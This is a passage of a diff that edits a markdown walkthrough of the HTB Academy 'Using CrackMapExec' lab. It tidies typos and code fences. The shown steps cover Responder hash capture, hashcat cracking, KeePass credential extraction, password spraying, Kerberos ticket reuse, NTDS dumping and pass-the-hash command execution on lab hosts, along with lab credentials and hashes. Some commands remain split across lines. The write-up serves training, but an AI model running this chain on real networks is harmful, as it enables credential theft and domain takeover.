-*_Figure 78.4 — Lab execution and output verification (Page 78)_*
+*Figure 78.4 — Lab execution and output verification (Page 78)*
 
 
-It says a 'searchConnector-ms' file 'secret' was created. Lets check the
+It says a 'searchConnector-ms' file 'secret' was created. Let's check the
+
+```bash
 responder:
+```
 
 We've got a hash! Which belongs to 'james'. The hash is NTLMv2 hash, so we
 will intercept it with hashcat -m 5600, and 'rockyou.txt' wordlist:
@@ -2483,23 +2596,22 @@ The password is '04apple'.
 
 We've obtained new credentials: 'james:04apple'.
 With james's credentials – we can check for GMSA – 'Group Managed Service
-Account'. Lets check for those in 'DC01':
+Account'. Let's check for those in 'DC01':
 ```bash
-sudo proxychains -q crackmapexec ldap 172.16.15.3 -u james -
-p 04apple --gmsa
+sudo proxychains -q crackmapexec ldap 172.16.15.3 -u james -p 04apple --gmsa
 ```
 
 ![Figure 79.1 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/using-crackmapexec/p079_01.jpg)
-*_Figure 79.1 — Lab execution and output verification (Page 79)_*
+*Figure 79.1 — Lab execution and output verification (Page 79)*
 
 ![Figure 79.2 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/using-crackmapexec/p079_02.jpg)
-*_Figure 79.2 — Lab execution and output verification (Page 79)_*
+*Figure 79.2 — Lab execution and output verification (Page 79)*
 
 ![Figure 79.3 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/using-crackmapexec/p079_03.jpg)
-*_Figure 79.3 — Lab execution and output verification (Page 79)_*
+*Figure 79.3 — Lab execution and output verification (Page 79)*
 
 ![Figure 79.4 — Lab execution and output verification (Page 79)](/assets/images/posts/htb-academy/using-crackmapexec/p079_04.jpg)
-*_Figure 79.4 — Lab execution and output verification (Page 79)_*
+*Figure 79.4 — Lab execution and output verification (Page 79)*
 
 
 > **Lab Question (Page 80)**: Read the flag from the shared folder Ccache.
@@ -2509,7 +2621,7 @@ p 04apple --gmsa
 
 #### Technical Methodology & Exploit Execution:
 
-using 'svc_devadm$' user – lets run shares enumeration to 'DEV01' to
+using 'svc_devadm$' user – let's run shares enumeration to 'DEV01' to
 see to what shares the user has access to:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
@@ -2519,26 +2631,25 @@ svc_devadm$ -H 02f9f62c9512a096d9d0873a203fa0a4 --shares
 
 'svc_devadm$' has READ and WRITE access to both 'C$' and 'Admin$' shares.
 
-Lets use the 'spidering' technique to look into the 'C$' share for some txt files,
+Let's use the 'spidering' technique to look into the 'C$' share for some txt files,
 see what we can find:
 
 ![Figure 80.1 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/using-crackmapexec/p080_01.jpg)
-*_Figure 80.1 — Lab execution and output verification (Page 80)_*
+*Figure 80.1 — Lab execution and output verification (Page 80)*
 
 ![Figure 80.2 — Lab execution and output verification (Page 80)](/assets/images/posts/htb-academy/using-crackmapexec/p080_02.jpg)
-*_Figure 80.2 — Lab execution and output verification (Page 80)_*
+*Figure 80.2 — Lab execution and output verification (Page 80)*
 
 
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
-svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' --spider
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' --spider C$ --pattern txt
 ```
-C$ --pattern txt
 
 
 There seems to be the presence of 'KeePass' in the host.
 
-Lets see what we can find in there using the 'keepass_discover' module:
+Let's see what we can find in there using the 'keepass_discover' module:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
 svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M
@@ -2548,35 +2659,31 @@ keepass_discover
 
 We've found 'Roaming\KeePass\KeePass.config.xml' file
 
-Lets extract whatever data we can from it:
+Let's extract whatever data we can from it:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
-svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M keepass_trigger -o ACTION=ADD KEEPASS_CONFIG_PATH=C:/Users/Administrator/AppData/Roaming/K eePass/KeePass.config.xml
 ```
-keepass_trigger -o ACTION=ADD
-KEEPASS_CONFIG_PATH=C:/Users/Administrator/AppData/Roaming/K
-eePass/KeePass.config.xml
 *remember – the path is with forward slash ('/'). *
 
 ![Figure 81.1 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/using-crackmapexec/p081_01.jpg)
-*_Figure 81.1 — Lab execution and output verification (Page 81)_*
+*Figure 81.1 — Lab execution and output verification (Page 81)*
 
 ![Figure 81.2 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/using-crackmapexec/p081_02.jpg)
-*_Figure 81.2 — Lab execution and output verification (Page 81)_*
+*Figure 81.2 — Lab execution and output verification (Page 81)*
 
 
 →
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.20 -u
-svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M
+svc_devadm$ -H '02f9f62c9512a096d9d0873a203fa0a4' -M keepass_trigger -o ACTION=POLL
 ```
-keepass_trigger -o ACTION=POLL
 
 
 The extracted data was downloaded to our attacking pwnbox in
 '/tmp/export.xml'.
 
-Lets open the downloaded '/tmp/export.xml' file, filtering for the key-word
+Let's open the downloaded '/tmp/export.xml' file, filtering for the key-word
 'password':
 ```bash
 cat /tmp/export.xml | grep Password -B 1 -A 1 -i
@@ -2587,13 +2694,13 @@ line below it and the line above it. *
 There is a password 'ASU934as0-dm23asd!', but to whom it belongs?
 
 ![Figure 82.1 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/using-crackmapexec/p082_01.jpg)
-*_Figure 82.1 — Lab execution and output verification (Page 82)_*
+*Figure 82.1 — Lab execution and output verification (Page 82)*
 
 ![Figure 82.2 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/using-crackmapexec/p082_02.jpg)
-*_Figure 82.2 — Lab execution and output verification (Page 82)_*
+*Figure 82.2 — Lab execution and output verification (Page 82)*
 
 ![Figure 82.3 — Lab execution and output verification (Page 82)](/assets/images/posts/htb-academy/using-crackmapexec/p082_03.jpg)
-*_Figure 82.3 — Lab execution and output verification (Page 82)_*
+*Figure 82.3 — Lab execution and output verification (Page 82)*
 
 
 We will have to find the user to whom the password belongs with password
@@ -2610,7 +2717,7 @@ using the fact 'james' has access to the '--users' list in 'DC01'.
 It is actually more recommended as it produces far less usernames than the '--
 rid-brute'. However, both methods will work*
 
-Lets spray:
+Let's spray:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u
 userslist.txt -p 'ASU934as0-dm23asd!' | grep '[+]'
@@ -2618,7 +2725,7 @@ userslist.txt -p 'ASU934as0-dm23asd!' | grep '[+]'
 
 
 We've found a user – 'nick'.
-We have now the credentials 'nick:ASU934as0-dm23asd!'. Lets see to what
+We have now the credentials 'nick:ASU934as0-dm23asd!'. Let's see to what
 shares he can access in 'DC01':
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
@@ -2626,13 +2733,13 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 ```
 
 ![Figure 83.1 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/using-crackmapexec/p083_01.jpg)
-*_Figure 83.1 — Lab execution and output verification (Page 83)_*
+*Figure 83.1 — Lab execution and output verification (Page 83)*
 
 ![Figure 83.2 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/using-crackmapexec/p083_02.jpg)
-*_Figure 83.2 — Lab execution and output verification (Page 83)_*
+*Figure 83.2 — Lab execution and output verification (Page 83)*
 
 
-'nick' has READ and WRITE permissions to 'Ccashe' share. Lets look for a flag in
+'nick' has READ and WRITE permissions to 'Ccashe' share. Let's look for a flag in
 there:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
@@ -2640,7 +2747,7 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 ```
 
 
-Here is the flag, right in the share. Lets download it:
+Here is the flag, right in the share. Let's download it:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 'ASU934as0-dm23asd!' --share Ccache --get-file flag.txt
@@ -2651,13 +2758,13 @@ flag.txt
 And read it:
 
 ![Figure 84.1 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/using-crackmapexec/p084_01.jpg)
-*_Figure 84.1 — Lab execution and output verification (Page 84)_*
+*Figure 84.1 — Lab execution and output verification (Page 84)*
 
 ![Figure 84.2 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/using-crackmapexec/p084_02.jpg)
-*_Figure 84.2 — Lab execution and output verification (Page 84)_*
+*Figure 84.2 — Lab execution and output verification (Page 84)*
 
 ![Figure 84.3 — Lab execution and output verification (Page 84)](/assets/images/posts/htb-academy/using-crackmapexec/p084_03.jpg)
-*_Figure 84.3 — Lab execution and output verification (Page 84)_*
+*Figure 84.3 — Lab execution and output verification (Page 84)*
 
 
 > **Lab Question (Page 85)**: Gain access to the DC01 and submit the contents of the flag located in C:\Users\Administrator\Desktop\flag.txt.
@@ -2667,7 +2774,7 @@ And read it:
 
 #### Technical Methodology & Exploit Execution:
 
-lets begin by take a look once again to the 'Cache' share using 'nick'
+let's begin by take a look once again to the 'Cache' share using 'nick'
 user. maybe there is some Kerberos ticket lying in there:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
@@ -2676,7 +2783,7 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
 
 
 There is a ticket, belonging to the service user 'svc_inlaneadm'.
-Lets download it, and load it to our environment variable 'KRB5CCNAME' so we
+Let's download it, and load it to our environment variable 'KRB5CCNAME' so we
 can use 'svc_inlaneadm' account:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u nick -p
@@ -2688,17 +2795,20 @@ svc_inlaneadm@INLANEFREIGHT.LOCAL_krbtgt~INLANEFREIGHT.LOCAL
 @INLANEFREIGHT.LOCAL.ccaches
 
 
-File downloaded to our attacking pwnbox. Lets put it in our environment
+File downloaded to our attacking pwnbox. Let's put it in our environment
 variable 'KRB5CCNAME':
-export
-KRB5CCNAME=svc_inlaneadm@INLANEFREIGHT.LOCAL_krbtgt~INLANEFR
+
+```bash
+export KRB5CCNAME=svc_inlaneadm@INLANEFREIGHT.LOCAL_krbtgt~INLANEFR
+```
+
 EIGHT.LOCAL@INLANEFREIGHT.LOCAL.ccaches
 
 ![Figure 85.1 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/using-crackmapexec/p085_01.jpg)
-*_Figure 85.1 — Lab execution and output verification (Page 85)_*
+*Figure 85.1 — Lab execution and output verification (Page 85)*
 
 ![Figure 85.2 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/using-crackmapexec/p085_02.jpg)
-*_Figure 85.2 — Lab execution and output verification (Page 85)_*
+*Figure 85.2 — Lab execution and output verification (Page 85)*
 
 
 Now we should be able to run operating using 'svc_inlaneadm' with Kerberos
@@ -2723,16 +2833,16 @@ sudo proxychains -q crackmapexec smb 172.16.15.3 --use-kcache --ntds --user 'Adm
 *
 
 ![Figure 86.1 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/using-crackmapexec/p086_01.jpg)
-*_Figure 86.1 — Lab execution and output verification (Page 86)_*
+*Figure 86.1 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.2 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/using-crackmapexec/p086_02.jpg)
-*_Figure 86.2 — Lab execution and output verification (Page 86)_*
+*Figure 86.2 — Lab execution and output verification (Page 86)*
 
 ![Figure 86.3 — Lab execution and output verification (Page 86)](/assets/images/posts/htb-academy/using-crackmapexec/p086_03.jpg)
-*_Figure 86.3 — Lab execution and output verification (Page 86)_*
+*Figure 86.3 — Lab execution and output verification (Page 86)*
 
 
-Lets use pass the hash on the Administrator user to obtain the flag, using smb
+Let's use pass the hash on the Administrator user to obtain the flag, using smb
 command execution:
 ```bash
 sudo proxychains -q crackmapexec smb 172.16.15.3 -u
@@ -2745,7 +2855,7 @@ C:\Users\Administrator\Desktop\flag.txt'
 be used to obtain the flag *
 
 ![Figure 87.1 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/using-crackmapexec/p087_01.jpg)
-*_Figure 87.1 — Lab execution and output verification (Page 87)_*
+*Figure 87.1 — Lab execution and output verification (Page 87)*
 
 
 ---
